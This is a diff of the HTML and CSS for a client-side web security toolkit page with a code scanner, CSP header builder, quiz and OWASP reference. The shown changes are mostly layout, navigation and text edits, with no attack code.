@@ -1,155 +1,258 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-  <meta charset="UTF-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <meta name="google-site-verification" content="2Q4gEr9VJmQhZMMkI4hJve6eQRPymHbEnfN3ex-xC0s">
-  <title>Secure Code Scanner – OWASP Top 10, SQL Injection, XSS & CSP Generator</title>
-  <meta name="description" content="Free client‑side code scanner for OWASP Top 10, SQL injection, XSS, and CSP generation. No data leaves your browser.">
-  <meta name="keywords" content="vulnerability scanner, cybersecurity tools, static code scanner, web security, input sanitization, CSP builder, penetration testing, OWASP Top 10, SQL injection, XSS, CSP">
-  <meta name="author" content="Nadeeja">
-  <!-- OpenGraph / Twitter -->
-  <meta property="og:title" content="Sanitize | IOSecure Code Scanner">
-  <meta property="og:description" content="Free client‑side tool to scan code snippets for security vulnerabilities, test input sanitization, and generate CSP headers.">
-  <meta property="og:type" content="website">
-  <meta property="og:url" content="https://iosecure-code-scanner.site">
-  <link rel="icon" type="image/png" sizes="48x48" href="/favicon.png">
-  <link rel="icon" type="image/png" sizes="192x192" href="/favicon.png">
-  <link rel="shortcut icon" href="/favicon.ico">
-  <!-- Google Tag Manager -->
-  <script async src="https://www.googletagmanager.com/gtag/js?id=G-LWHP912FXJ"></script>
-  <script async src="https://pagead2.googlesyndication.com/pagead/js/adsbygoogle.js?client=ca-pub-5918284561174414" crossorigin="anonymous"></script>
-  <script>
-    window.dataLayer = window.dataLayer || [];
-    function gtag(){dataLayer.push(arguments);}
-    gtag('js', new Date());
-    gtag('config', 'G-LWHP912FXJ');
-  </script>
-  <!-- Fonts -->
-  <link rel="preconnect" href="https://fonts.googleapis.com">
-  <link href="https://fonts.googleapis.com/css2?family=Fraunces:opsz,wght@9..144,400;9..144,560;9..144,650&family=Public+Sans:wght@400;500;600;700&family=IBM+Plex+Mono:wght@400;500;600&display=swap" rel="stylesheet">
-  <style>
-    :root{
-      --bg:#eef1ea;--paper:#fffdf9;--paper2:#f6f3ec;--line:#d9ddce;
-      --ink:#22301f;--muted:#647063;--safe:#2f6f5e;--safe-bg:#e5f0e9;
-      --danger:#a04f37;--danger-bg:#f6e6de;--warn:#96741f;--warn-bg:#f4ecd9;
-      --info:#255d84;--info-bg:#e1edf5;
-      --shadow:0 1px 2px rgba(30,40,25,.05),0 8px 24px rgba(30,40,25,.06);
-    }
-    *{box-sizing:border-box}
-    html{overflow-x:hidden}
-    body{margin:0;background:var(--bg);color:var(--ink);font:15px/1.5 "Public Sans",system-ui,sans-serif}
-    h1,h2,h3{font-family:"Fraunces",Georgia,serif;font-weight:560;margin:0}
-    code,pre,.mono{font-family:"IBM Plex Mono",ui-monospace,Consolas,monospace}
-    button:focus-visible,input:focus-visible,textarea:focus-visible,select:focus-visible{outline:2px solid var(--safe);outline-offset:2px}
-    .shell{display:grid;grid-template-columns:240px minmax(0,1fr);min-height:100vh}
-    aside{border-right:1px solid var(--line);padding:24px 18px;position:sticky;top:0;height:100vh;overflow-y:auto;background:var(--bg)}
-    .brand{display:flex;align-items:center;gap:10px;margin-bottom:8px}
-    .mark{width:36px;height:36px;border-radius:9px;background:var(--safe);color:#fff;display:grid;place-items:center;font-family:"Fraunces",serif;font-weight:650;font-size:18px;box-shadow:0 2px 6px rgba(47,111,94,.3)}
-    aside h1{font-size:20px;line-height:1.2}
-    .tagline{color:var(--muted);font-size:12.5px;margin:4px 0 22px;line-height:1.4}
-    .navgroup{margin-bottom:20px}
-    .navgroup h3{font-size:11px;text-transform:uppercase;letter-spacing:.08em;color:var(--muted);font-family:"Public Sans";font-weight:700;margin-bottom:8px}
-    .navbtn{display:flex;align-items:center;justify-content:space-between;width:100%;text-align:left;border:0;background:none;padding:9px 11px;border-radius:7px;color:var(--muted);cursor:pointer;font:500 13px "Public Sans";transition:all .15s}
-    .navbtn:hover{background:var(--paper2);color:var(--ink)}
-    .navbtn.active{background:var(--safe-bg);color:var(--safe);font-weight:600}
-    .navbtn .navbadge{font-size:10px;padding:2px 6px;border-radius:99px;background:rgba(0,0,0,.06)}
-    .navbtn.active .navbadge{background:var(--safe);color:#fff}
-    .footnote{font-size:11px;color:var(--muted);line-height:1.55;border-top:1px solid var(--line);padding-top:14px;margin-top:16px}
-    .author-card{margin-top:18px;padding:12px;border:1px solid var(--line);border-radius:9px;background:var(--paper);text-align:center}
-    .author-card .name{font-size:12px;color:var(--muted);margin-bottom:6px}
-    .author-card .links{display:flex;gap:10px;justify-content:center}
-    .author-card a{font-size:11.5px;color:var(--safe);text-decoration:none;font-weight:600}
-    .author-card a:hover{text-decoration:underline}
-    main{padding:36px 40px;max-width:1080px;min-width:0}
-    .hero{margin-bottom:26px}
-    .hero h1{font-size:30px;line-height:1.2;max-width:20ch}
-    .hero p{max-width:65ch;color:var(--muted);font-size:14.5px;margin-top:8px}
-    /* ---------- NEW: Fixed top navigation ---------- */
-    .top-nav{
-      position:fixed;top:0;width:100%;background:#fff;box-shadow:0 2px 6px rgba(0,0,0,.08);z-index:1000;
-    }
-    .top-nav .container{
-      max-width:1080px;margin:auto;padding:0 2rem;display:flex;justify-content:space-between;align-items:center;height:60px;
-    }
-    .top-nav a{
-      color:var(--ink);font-size:1rem;font-weight:500;text-decoration:none;margin-left:1rem;
-      transition:color .2s;white-space:nowrap;
-    }
-    .top-nav a:hover{color:var(--safe);}
-    /* ---------- END NEW NAV ---------- */
-  </style>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="google-site-verification" content="2Q4gEr9VJmQhZMMkI4hJve6eQRPymHbEnfN3ex-xC0s" />
+    <title>Sanitize | IOSecure Code Scanner &amp; Input Defense Toolkit</title>
+
+    <!-- SEO Meta Tags -->
+    <meta name="description" content="Free client-side cybersecurity tool to scan code snippets for security vulnerabilities, test context-aware input sanitization, and generate Content-Security-Policies.">
+    <meta name="keywords" content="vulnerability scanner, cybersecurity tools, static code scanner, web security, input sanitization, CSP builder, penetration testing">
+    <meta name="author" content="Nadeeja">
+
+    <!-- OpenGraph Meta Tags -->
+    <meta property="og:title" content="Sanitize | IOSecure Code Scanner">
+    <meta property="og:description" content="Free client-side tool to scan code snippets for security vulnerabilities, test input sanitization, and generate CSP headers.">
+    <meta property="og:type" content="website">
+    <meta property="og:url" content="https://iosecure-code-scanner.site">
+
+    <!-- Favicon for Browsers and Google Search -->
+    <link rel="icon" type="image/png" sizes="48x48" href="/favicon.png">
+    <link rel="icon" type="image/png" sizes="192x192" href="/favicon.png">
+    <link rel="shortcut icon" href="/favicon.ico">
+
+    <!-- Google tag (gtag.js) -->
+    <script async src="https://www.googletagmanager.com/gtag/js?id=G-LWHP912FXJ"></script>
+    <script async src="https://pagead2.googlesyndication.com/pagead/js/adsbygoogle.js?client=ca-pub-5918284561174414" crossorigin="anonymous"></script>
+    <script>
+      window.dataLayer = window.dataLayer || [];
+      function gtag(){dataLayer.push(arguments);}
+      gtag('js', new Date());
+      gtag('config', 'G-LWHP912FXJ');
+    </script>
+
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link href="https://fonts.googleapis.com/css2?family=Fraunces:opsz,wght@9..144,400;9..144,560;9..144,650&family=Public+Sans:wght@400;500;600;700&family=IBM+Plex+Mono:wght@400;500;600&display=swap" rel="stylesheet">
+<style>
+:root{
+ --bg:#eef1ea;--paper:#fffdf9;--paper2:#f6f3ec;--line:#d9ddce;
+ --ink:#22301f;--muted:#647063;--safe:#2f6f5e;--safe-bg:#e5f0e9;
+ --danger:#a04f37;--danger-bg:#f6e6de;--warn:#96741f;--warn-bg:#f4ecd9;
+ --info:#255d84;--info-bg:#e1edf5;
+ --shadow:0 1px 2px rgba(30,40,25,.05),0 8px 24px rgba(30,40,25,.06);
+}
+ *{box-sizing:border-box}
+ html{overflow-x:hidden}
+body{margin:0;background:var(--bg);color:var(--ink);font:15px/1.5 "Public Sans",system-ui,sans-serif;}
+h1,h2,h3{font-family:"Fraunces",Georgia,serif;font-weight:560;margin:0}
+code,pre,.mono{font-family:"IBM Plex Mono",ui-monospace,Consolas,monospace}
+button:focus-visible,input:focus-visible,textarea:focus-visible,select:focus-visible{outline:2px solid var(--safe);outline-offset:2px}
+ .shell{display:grid;grid-template-columns:240px minmax(0,1fr);min-height:100vh}
+aside{border-right:1px solid var(--line);padding:24px 18px;position:sticky;top:0;height:100vh;overflow-y:auto;background:var(--bg)}
+.brand{display:flex;align-items:center;gap:10px;margin-bottom:8px}
+.mark{width:36px;height:36px;border-radius:9px;background:var(--safe);color:#fff;display:grid;place-items:center;font-family:"Fraunces",serif;font-weight:650;font-size:18px;box-shadow:0 2px 6px rgba(47,111,94,.3)}
+aside h1{font-size:20px;line-height:1.2}
+aside .tagline{color:var(--muted);font-size:12.5px;margin:4px 0 22px;line-height:1.4}
+.navgroup{margin-bottom:20px}
+.navgroup h3{font-size:11px;text-transform:uppercase;letter-spacing:.08em;color:var(--muted);font-family:"Public Sans";font-weight:700;margin-bottom:8px}
+.navbtn{display:flex;align-items:center;justify-content:space-between;width:100%;text-align:left;border:0;background:none;padding:9px 11px;border-radius:7px;color:var(--muted);cursor:pointer;font:500 13px "Public Sans";transition:all .15s ease}
+.navbtn:hover{background:var(--paper2);color:var(--ink)}
+.navbtn.active{background:var(--safe-bg);color:var(--safe);font-weight:600}
+.navbtn .navbadge{font-size:10px;padding:2px 6px;border-radius:99px;background:rgba(0,0,0,.06)}
+.navbtn.active .navbadge{background:var(--safe);color:#fff}
+.footnote{font-size:11px;color:var(--muted);line-height:1.55;border-top:1px solid var(--line);padding-top:14px;margin-top:16px}
+.author-card{margin-top:18px;padding:12px;border:1px solid var(--line);border-radius:9px;background:var(--paper);text-align:center}
+.author-card .name{font-size:12px;color:var(--muted);margin-bottom:6px}
+.author-card .links{display:flex;gap:10px;justify-content:center}
+.author-card a{font-size:11.5px;color:var(--safe);text-decoration:none;font-weight:600}
+.author-card a:hover{text-decoration:underline}
+
+ main{padding:36px 40px;max-width:1080px;min-width:0}
+.hero{margin-bottom:26px}
+.hero h1{font-size:30px;line-height:1.2;max-width:20ch}
+.hero p{max-width:65ch;color:var(--muted);font-size:14.5px;margin-top:8px}
+
+.contexts{display:flex;gap:6px;flex-wrap:wrap;margin:20px 0 18px;border-bottom:1px solid var(--line);padding-bottom:14px}
+.ctxbtn{border:1px solid var(--line);background:var(--paper);padding:8px 13px;border-radius:99px;cursor:pointer;font:500 12.5px "Public Sans";color:var(--muted);transition:all .15s}
+.ctxbtn:hover{border-color:var(--ink);color:var(--ink)}
+.ctxbtn.active{background:var(--ink);color:var(--paper);border-color:var(--ink)}
+
+.workbench{display:grid;grid-template-columns:1fr 1fr;gap:18px;align-items:start}
+ .card{background:var(--paper);border:1px solid var(--line);border-radius:12px;padding:20px;box-shadow:var(--shadow);min-width:0}
+.card h2{font-size:16px;margin-bottom:4px}
+.card .sub{color:var(--muted);font-size:12.5px;margin-bottom:12px}
+
+textarea{width:100%;min-height:110px;border:1px solid var(--line);border-radius:8px;padding:11px;background:var(--paper2);color:var(--ink);resize:vertical;font:13px "IBM Plex Mono";outline:0;transition:border-color .15s}
+textarea:focus{border-color:var(--safe)}
+
+.panel{border-radius:9px;padding:13px;margin-top:12px;font:13px "IBM Plex Mono";white-space:pre-wrap;word-break:break-word;line-height:1.6;position:relative}
+.panel.danger{background:var(--danger-bg);border:1px solid #e2c3b3}
+.panel.safe{background:var(--safe-bg);border:1px solid #bfdbcd}
+.panellabel{font:600 11px "Public Sans";text-transform:uppercase;letter-spacing:.06em;margin-bottom:7px;display:flex;align-items:center;gap:6px;justify-content:space-between}
+.panellabel.danger{color:var(--danger)}
+.panellabel.safe{color:var(--safe)}
+.flag{background:rgba(160,79,55,.28);border-radius:3px;padding:0 2px;font-weight:700;color:#7a1d06}
+
+.explain{margin-top:14px;font-size:13.5px;color:#3c4a37;line-height:1.65}
+.explain b{color:var(--ink)}
+.typenote{margin-top:10px;font-size:12.5px;color:#6b5311;background:var(--warn-bg);border:1px solid #e3d6ac;border-radius:8px;padding:9px 11px;line-height:1.55}
+.typenote code{background:rgba(0,0,0,.06);padding:1px 4px;border-radius:3px}
+.snippet{margin-top:10px;background:#182218;color:#d8e5d3;border-radius:9px;padding:13px;font:12px/1.6 "IBM Plex Mono";overflow-x:auto}
+.snippet .cm{color:#889e82}
+
+.stat-row{display:flex;gap:10px;margin-top:12px;flex-wrap:wrap;align-items:center}
+.stat{background:var(--paper2);border:1px solid var(--line);border-radius:7px;padding:6px 11px;font-size:12px;color:var(--muted)}
+.stat b{color:var(--ink);font-family:"IBM Plex Mono"}
+
+.action-bar{display:flex;gap:8px;flex-wrap:wrap;margin:10px 0}
+.action-btn{border:1px solid var(--line);background:var(--paper2);border-radius:6px;padding:5px 9px;font:500 11.5px "Public Sans";color:var(--ink);cursor:pointer;display:inline-flex;align-items:center;gap:4px;transition:all .15s}
+.action-btn:hover{background:var(--paper);border-color:var(--safe);color:var(--safe)}
+
+.copybtn{border:1px solid var(--line);background:var(--paper);border-radius:6px;padding:4px 9px;font:500 11px "Public Sans";color:var(--muted);cursor:pointer;transition:all .15s}
+.copybtn:hover{background:var(--paper2);color:var(--ink);border-color:var(--muted)}
+
+.refhead{margin:0 0 16px}
+.refgrid{display:grid;grid-template-columns:1fr 1fr;gap:14px}
+.refcard{background:var(--paper);border:1px solid var(--line);border-radius:11px;padding:17px}
+.refcard h3{font-size:14.5px;margin-bottom:6px}
+.refcard .principle{color:var(--safe);font:600 12px "Public Sans";margin-bottom:8px}
+.refcard p{color:var(--muted);font-size:13px;line-height:1.6;margin:0}
+.section-heading{font-size:19px;margin:32px 0 14px}
+
+.page{display:none}
+.page.active{display:block}
+
+/* Scanner Enhanced Styles */
+.scanner-controls{display:flex;justify-content:space-between;align-items:center;flex-wrap:wrap;gap:10px;margin:12px 0 14px}
+.preset-group{display:flex;align-items:center;gap:6px;flex-wrap:wrap}
+.filter-tabs{display:flex;gap:6px;flex-wrap:wrap}
+.filter-tab{border:1px solid var(--line);background:var(--paper);padding:6px 11px;border-radius:6px;font:500 12px "Public Sans";cursor:pointer;color:var(--muted)}
+.filter-tab.active{background:var(--ink);color:#fff;border-color:var(--ink)}
+.findcard{background:var(--paper);border:1px solid var(--line);border-radius:11px;padding:16px;box-shadow:var(--shadow);transition:border-color .15s}
+.findcard.high{border-left:4px solid var(--danger)}
+.findcard.medium{border-left:4px solid var(--warn)}
+.findcard.low{border-left:4px solid var(--info)}
+.findhead{display:flex;justify-content:space-between;align-items:flex-start;gap:10px;flex-wrap:wrap}
+.findhead h3{font-size:14.5px;display:flex;align-items:center;gap:6px}
+.badge{font:600 11px "Public Sans";border-radius:99px;padding:3px 9px;white-space:nowrap;display:inline-flex;align-items:center;gap:4px}
+.code-preview{margin-top:10px;background:#182218;color:#d8e5d3;border-radius:8px;padding:10px 12px;font:12px/1.5 "IBM Plex Mono";overflow-x:auto}
+.code-preview .line-num{color:#647560;user-select:none;margin-right:10px}
+.code-preview mark{background:#a04f37;color:#fff;border-radius:2px;padding:0 2px}
+ .file-drop{border:1px dashed var(--line);border-radius:9px;padding:12px 14px;margin-top:12px;background:var(--paper2);display:flex;align-items:center;justify-content:space-between;gap:12px;flex-wrap:wrap;transition:border-color .15s,background .15s}
+ .file-drop.dragover{border-color:var(--safe);background:var(--safe-bg)}
+ .file-drop label{font-size:12px;color:var(--muted);cursor:pointer}
+ .file-drop input[type=file]{font-size:12px;max-width:100%}
+ .scan-status{font-size:11.5px;color:var(--muted);min-height:18px;margin-top:6px}
+ .finding-actions{display:flex;gap:6px;flex-wrap:wrap;margin-top:10px}
+ .findcard.reviewed{opacity:.72}
+ .reviewed-label{font-size:11px;color:var(--safe);font-weight:600}
+ .history-list{display:grid;gap:8px}
+ .history-item{border:1px solid var(--line);border-radius:8px;padding:10px 12px;background:var(--paper2);display:flex;justify-content:space-between;align-items:center;gap:10px;flex-wrap:wrap}
+ .history-meta{font-size:12px;color:var(--muted)}
+ .history-meta b{color:var(--ink)}
+ .compare-box{margin-top:12px;padding:11px;border-radius:8px;background:var(--info-bg);color:var(--ink);font-size:12.5px;line-height:1.55}
+
+/* CSP & Quiz Styles */
+.cspopt{display:flex;gap:9px;align-items:flex-start;font-size:13px;color:var(--ink);padding:8px 0;border-bottom:1px solid var(--paper2)}
+.cspopt small{display:block;color:var(--muted);font-size:11.5px;margin-top:2px}
+.cspfield{display:block;margin-top:14px;color:var(--muted);font-size:11.5px;font-weight:600}
+.cspinput{width:100%;padding:9px;margin-top:5px;border:1px solid var(--line);border-radius:8px;background:var(--paper2);color:var(--ink);font:13px "IBM Plex Mono";outline:0}
+.quizopt{border:1px solid var(--line);border-radius:9px;padding:12px 14px;text-align:left;background:var(--paper2);cursor:pointer;font:500 13.5px "Public Sans";color:var(--ink);transition:all .15s}
+.quizopt:hover:not(:disabled){border-color:var(--safe);background:var(--paper)}
+.quizopt:disabled{cursor:default}
+.quiz-progress{height:6px;background:var(--line);border-radius:99px;overflow:hidden;margin:12px 0 16px}
+.quiz-progress-fill{height:100%;background:var(--safe);width:0%;transition:width .25s ease}
+
+/* Quick toast notification */
+ #toast{position:fixed;bottom:24px;right:24px;background:var(--ink);color:#fff;padding:10px 18px;border-radius:8px;font-size:12.5px;font-weight:500;box-shadow:0 6px 18px rgba(0,0,0,.2);opacity:0;pointer-events:none;transition:opacity .2s;z-index:9999;max-width:calc(100vw - 48px);text-align:center}
+
+@media(max-width:900px){
+ .shell{grid-template-columns:1fr}
+ aside{position:static;height:auto;border-right:0;border-bottom:1px solid var(--line)}
+ .workbench,.refgrid{grid-template-columns:1fr}
+ main{padding:24px 18px}
+}
+
+@media(max-width:600px){
+ aside{padding:16px 12px}
+ main{padding:18px 12px}
+ .hero h1{font-size:25px}
+ .hero p{font-size:13.5px}
+ .card{padding:14px;border-radius:10px}
+ .workbench{gap:12px}
+ .contexts{gap:5px;margin-top:14px}
+ .ctxbtn{padding:7px 10px;font-size:12px}
+ .scanner-controls{align-items:stretch}
+ .preset-group{width:100%}
+ .preset-group .action-btn{flex:1 1 auto}
+ .filter-tabs{width:100%}
+ .filter-tabs .filter-tab{flex:1 1 auto}
+ .filter-tabs .action-btn{width:100%;margin-left:0 !important;justify-content:center}
+ .findhead h3{min-width:0;flex:1}
+ .file-drop{align-items:stretch}
+ .file-drop label{width:100%}
+ .file-drop input[type=file]{width:100%}
+ #toast{left:12px;right:12px;bottom:12px;max-width:none}
+}
+</style>
 </head>
 <body>
-  <!-- ---------- NEW: Fixed top navigation ---------- -->
-  <nav class="top-nav">
-    <div class="container">
-      <a href="#">Home</a>
-      <a href="#scanner">Scanner</a>
-      <a href="#guides">Guides</a>
-      <a href="#csp">CSP</a>
-      <a href="#quiz">Quiz</a>
-      <a href="#reference">Reference</a>
-    </div>
-  </nav>
-  <!-- ---------- END NEW NAV ---------- -->
+<div class="shell">
+<aside>
+ <div class="brand">
+  <div class="mark">S</div>
+  <div>
+   <h1>Sanitize</h1>
+   <span style="font-size:11px;color:var(--safe);font-weight:600">v2.0 Pro Security Suite</span>
+  </div>
+ </div>
+ <div class="tagline">Browser-based defense studio & static security scanner for modern web stacks.</div>
 
-  <div class="shell">
-  <aside>
-    <div class="brand">
-      <div class="mark">S</div>
-      <div>
-       <h1>Sanitize</h1>
-       <span style="font-size:11px;color:var(--safe);font-weight:600">v2.0 Pro Security Suite</span>
-      </div>
-    </div>
-    <div class="tagline">Browser-based defense studio & static security scanner for modern web stacks.</div>
+ <div class="navgroup">
+  <h3>Toolkit</h3>
+  <button class="navbtn active" data-page="workbench" onclick="goPage('workbench',this)">
+   <span>Context playground</span><span class="navbadge">12</span>
+  </button>
+  <button class="navbtn" data-page="scanner" onclick="goPage('scanner',this)">
+    <span>Code scanner</span><span class="navbadge" id="navScanBadge">31 rules</span>
+  </button>
+  <button class="navbtn" data-page="csp" onclick="goPage('csp',this)">
+   <span>CSP builder</span><span class="navbadge">Level 3</span>
+  </button>
+  <button class="navbtn" data-page="quiz" onclick="goPage('quiz',this)">
+   <span>Defense quiz</span><span class="navbadge">10 Qs</span>
+  </button>
+  <button class="navbtn" data-page="reference" onclick="goPage('reference',this)">
+   <span>Vulnerability reference</span><span class="navbadge">OWASP</span>
+  </button>
+ </div>
 
-    <div class="navgroup">
-      <h3>Toolkit</h3>
-      <button class="navbtn active" data-page="workbench" onclick="goPage('workbench',this)">
-       <span>Context playground</span><span class="navbadge">12</span>
-      </button>
-      <button class="navbtn" data-page="scanner" onclick="goPage('scanner',this)">
-        <span>Code scanner</span><span class="navbadge" id="navScanBadge">31 rules</span>
-      </button>
-      <button class="navbtn" data-page="csp" onclick="goPage('csp',this)">
-        <span>CSP builder</span><span class="navbadge">Level 3</span>
-      </button>
-      <button class="navbtn" data-page="quiz" onclick="goPage('quiz',this)">
-        <span>Defense quiz</span><span class="navbadge">10 Qs</span>
-      </button>
-      <button class="navbtn" data-page="reference" onclick="goPage('reference',this)">
-        <span>Vulnerability reference</span><span class="navbadge">OWASP</span>
-      </button>
-    </div>
+ <div class="footnote">
+  Runs 100% locally in your web browser. No code or input is ever uploaded to any server. Completely safe for proprietary or internal code audit.
+ </div>
 
-    <div class="footnote">
-     Runs 100% locally in your web browser. No code or input is ever uploaded to any server. Completely safe for proprietary or internal code audit.
-    </div>
+ <div class="author-card">
+  <div class="name">Developed by <b style="color:var(--ink);">Nadeeja</b></div>
+  <div class="links">
+   <a href="https://www.linkedin.com/in/nadeeja-hirun/" target="_blank" rel="noopener noreferrer">LinkedIn</a>
+   <span>·</span>
+   <a href="https://web.facebook.com/nadeeja.hirun.2025" target="_blank" rel="noopener noreferrer">Facebook</a>
+  </div>
+ </div>
+  <div style="margin-top: 15px; text-align: center;">
+    <a href="/blog.html" style="font-size: 13px; color: var(--safe); text-decoration: none; font-weight: 600; margin-right: 15px;">Security Blog</a>
+    <a href="/privacy.html" style="font-size: 11.5px; color: var(--muted); text-decoration: none;">Privacy Policy</a>
+</div>
+</aside>
 
-    <div class="author-card">
-     <div class="name">Developed by <b style="color:var(--ink);">Nadeeja</b></div>
-     <div class="links">
-      <a href="https://www.linkedin.com/in/nadeeja-hirun/" target="_blank" rel="noopener noreferrer">LinkedIn</a>
-      <span>·</span>
-      <a href="https://web.facebook.com/nadeeja.hirun.2025" target="_blank" rel="noopener noreferrer">Facebook</a>
-     </div>
-    </div>
-    <div style="margin-top: 15px; text-align: center;">
-     <a href="/blog.html" style="font-size: 13px; color: var(--safe); text-decoration: none; font-weight: 600; margin-right: 15px;">Security Blog</a>
-     <a href="/privacy.html" style="font-size: 11.5px; color: var(--muted); text-decoration: none;">Privacy Policy</a>
-    </div>
-  </aside>
-
-  <main>
+<main>
 
 <!-- PAGE 1: WORKBENCH -->
 <section id="workbench" class="page active">
  <div class="hero">
-   <h1 class="text-4xl md:text-5xl font-bold text-center text-white">Secure Code Scanner</h1>
-   <p class="text-center text-gray-600 md:w-2/3 mx-auto">Free client‑side code scanner for OWASP Top 10, SQL injection, XSS, and CSP generation. No data leaves your browser.</p>
-   <a href="#scanner" class="inline-block mt-6 bg-blue-600 hover:bg-blue-700 text-white font-semibold py-2 px-6 rounded">Start Scanning</a>
+  <h1>The fix depends on where the string lands.</h1>
+  <p>The exact same untrusted payload requires a completely different defense depending on the sink context. Select a destination sink below to see the exact transformation and why standard single escaping fails.</p>
  </div>
 
  <div class="contexts" id="contexts"></div>
@@ -204,15 +307,15 @@
 <!-- PAGE 2: SCANNER -->
 <section id="scanner" class="page">
  <div class="hero">
-   <h1>Static Vulnerability & Anti‑Pattern Scanner</h1>
-   <p>Paste your function, API route, or script. The scanner uses 31 security rules covering OWASP Top 10 vulnerabilities across JavaScript, Node.js, Python, PHP, Java, and Go.</p>
+  <h1>Static Vulnerability & Anti-Pattern Scanner</h1>
+   <p>Paste your function, API route, or script. The scanner uses 31 security rules covering OWASP Top 10 vulnerabilities across JavaScript, Node.js, Python, PHP, Java, and Go.</p>
  </div>
 
  <div class="card">
   <div style="display:flex;justify-content:space-between;align-items:center;flex-wrap:wrap;gap:8px">
    <div>
     <h2>Source Code Input</h2>
-    <div class="sub">No code leaves your machine — all heuristic regex and AST pattern matching is client‑side.</div>
+    <div class="sub">No code leaves your machine — all heuristic regex and AST pattern matching is client-side.</div>
    </div>
    <div class="preset-group">
     <span style="font-size:11.5px;color:var(--muted)">Load Sample:</span>
@@ -248,6 +351,7 @@
      <button class="action-btn" onclick="clearScannerPreferences()" style="margin-left:6px">Reset Ignored</button>
    </div>
   </div>
+ </div>
 
   <div id="scanResults" style="margin-top:16px;display:grid;gap:12px"></div>
   <div class="card" style="margin-top:16px">
@@ -261,13 +365,13 @@
    <div id="historyList" class="history-list"></div>
    <div id="historyCompare"></div>
   </div>
- </section>
+</section>
 
 <!-- PAGE 3: CSP BUILDER -->
 <section id="csp" class="page">
  <div class="hero">
-   <h1>Content‑Security‑Policy (CSP) Architect</h1>
-   <p>Generate production‑hardened CSP headers (Level 3) tailored to your application architecture. Mitigate XSS, data exfiltration, clickjacking, and packet sniffing.</p>
+  <h1>Content-Security-Policy (CSP) Architect</h1>
+  <p>Generate production-hardened CSP headers (Level 3) tailored to your application architecture. Mitigate XSS, data exfiltration, clickjacking, and packet sniffing.</p>
  </div>
 
  <div class="workbench">
@@ -276,7 +380,7 @@
     <h2>Policy Directives</h2>
     <div class="preset-group">
      <span style="font-size:11.5px;color:var(--muted)">Presets:</span>
-     <button class="action-btn" onclick="applyCspPreset('strict')">Strict Zero‑Trust</button>
+     <button class="action-btn" onclick="applyCspPreset('strict')">Strict Zero-Trust</button>
      <button class="action-btn" onclick="applyCspPreset('spa')">SPA (React/Vue)</button>
      <button class="action-btn" onclick="applyCspPreset('permissive')">CDN & Web Fonts</button>
     </div>
@@ -288,10 +392,10 @@
    <label class="cspfield">Extra Trusted Script / API Domains (e.g. cdn.jsdelivr.net *.google-analytics.com)</label>
    <input id="cspExtra" class="cspinput" placeholder="https://cdnjs.cloudflare.com *.googleapis.com" oninput="buildCSP()">
 
-   <label class="cspfield">Extra Connect‑Src / WebSockets (e.g. api.mysite.com wss://socket.mysite.com)</label>
+   <label class="cspfield">Extra Connect-Src / WebSockets (e.g. api.mysite.com wss://socket.mysite.com)</label>
    <input id="cspConnect" class="cspinput" placeholder="https://api.example.com wss://stream.example.com" oninput="buildCSP()">
 
-   <label class="cspfield">Violation Reporting Endpoint (report‑uri / report-to)</label>
+   <label class="cspfield">Violation Reporting Endpoint (report-uri / report-to)</label>
    <input id="cspReport" class="cspinput" placeholder="https://endpoint.report-uri.com/r/d/csp/enforce" oninput="buildCSP()">
   </div>
 
@@ -303,7 +407,7 @@
      <button class="copybtn" onclick="copyCspMeta(this)">Copy &lt;meta&gt; Tag</button>
     </div>
    </div>
-   <div class="sub">Standard HTTP Response Header: Content‑Security‑Policy</div>
+   <div class="sub">Standard HTTP Response Header: Content-Security-Policy</div>
    <div class="snippet" id="cspOut"></div>
 
    <div class="sub" style="margin-top:16px">HTML Equivalent Tag</div>
@@ -317,8 +421,8 @@
 <!-- PAGE 4: QUIZ -->
 <section id="quiz" class="page">
  <div class="hero">
-   <h1>Test Your Defensive Security Intuition</h1>
-   <p>10 scenario‑based challenges designed to test whether you recognize proper defensive patterns versus risky band‑aids.</p>
+  <h1>Test Your Defensive Security Intuition</h1>
+  <p>10 scenario-based challenges designed to test whether you recognize proper defensive patterns versus risky band-aids.</p>
  </div>
  <div class="card" id="quizCard" style="max-width:680px"></div>
 </section>
@@ -326,12 +430,12 @@
 <!-- PAGE 5: REFERENCE -->
 <section id="reference" class="page">
  <div class="hero">
-   <h1>OWASP Injection Classes & Core Remedies</h1>
-   <p>Vulnerabilities happen when execution context confuses data with instructions. Here is the exact architectural remedy for each major vulnerability category.</p>
+  <h1>OWASP Injection Classes & Core Remedies</h1>
+  <p>Vulnerabilities happen when execution context confuses data with instructions. Here is the exact architectural remedy for each major vulnerability category.</p>
  </div>
  <div class="refgrid" id="refgrid"></div>
 
- <h2 class="section-heading">Framework Auto‑Escaping Defaults & Escape Hatches</h2>
+ <h2 class="section-heading">Framework Auto-Escaping Defaults & Escape Hatches</h2>
  <p style="color:var(--muted);font-size:13.5px;margin-top:-6px;margin-bottom:16px;max-width:70ch">
   Modern web engines sanitize bindings automatically. Flaws typically occur when engineers utilize explicit bypasses ("escape hatches").
  </p>
@@ -342,296 +446,307 @@
   <h2 style="font-size: 24px; margin-bottom: 16px; font-family: 'Fraunces', serif;">Cybersecurity Blog & Educational Resources</h2>
 
   <article style="margin-bottom: 30px;">
-    <h3 style="font-size: 19px; margin-bottom: 10px; color: var(--ink);">1. The Shift Left: Why Client‑Side Code Scanning is Essential for Blue Teams</h3>
-    <p style="margin-bottom: 15px; line-height: 1.7;">In modern web development, the boundary between the client and server is increasingly blurred. As a Blue Team analyst or SOC operator, understanding where vulnerabilities are introduced is critical. Traditional Static Application Security Testing (SAST) tools often require heavy server‑side processing or CI/CD pipeline integration, which can slow down rapid development cycles.</p>
-    <p style="margin-bottom: 15px; line-height: 1.7;">This is where client‑side code scanning becomes a game‑changer. By executing heuristic regex and abstract syntax tree (AST) pattern matching directly in the browser, developers can identify Cross‑Site Scripting (XSS), insecure DOM manipulation (like unescaped innerHTML), and hardcoded secrets instantly. It brings security directly to the developer's workspace without compromising the privacy of proprietary code.</p>
+    <h3 style="font-size: 19px; margin-bottom: 10px; color: var(--ink);">1. The Shift Left: Why Client-Side Code Scanning is Essential for Blue Teams</h3>
